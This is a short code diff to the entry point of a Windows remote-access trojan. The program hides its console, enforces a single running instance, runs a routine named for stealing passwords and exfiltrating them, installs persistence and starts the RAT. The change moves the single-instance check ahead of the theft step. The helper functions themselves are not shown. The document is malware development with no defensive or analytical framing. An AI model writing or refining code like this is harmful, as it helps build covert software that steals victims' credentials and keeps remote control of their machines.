@@ -11,7 +11,7 @@
 int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
     ShowWindow(GetConsoleWindow(), SW_HIDE);
     FreeConsole();
-    bool first = ClaimRatInstance();
+    if (!ClaimRatInstance()) return 0;
 
     ULONG_PTR gpToken = 0;
     Gdiplus::GdiplusStartupInput gpsi;
@@ -19,10 +19,6 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
 
     SysData sys = RunStealPassAndExfil();
 
-    if (!first) {
-        if (gpToken) Gdiplus::GdiplusShutdown(gpToken);
-        return 0;
-    }
     InstallRatPersistence();
     RunRat(sys.user, sys.host);
     if (gpToken) Gdiplus::GdiplusShutdown(gpToken);
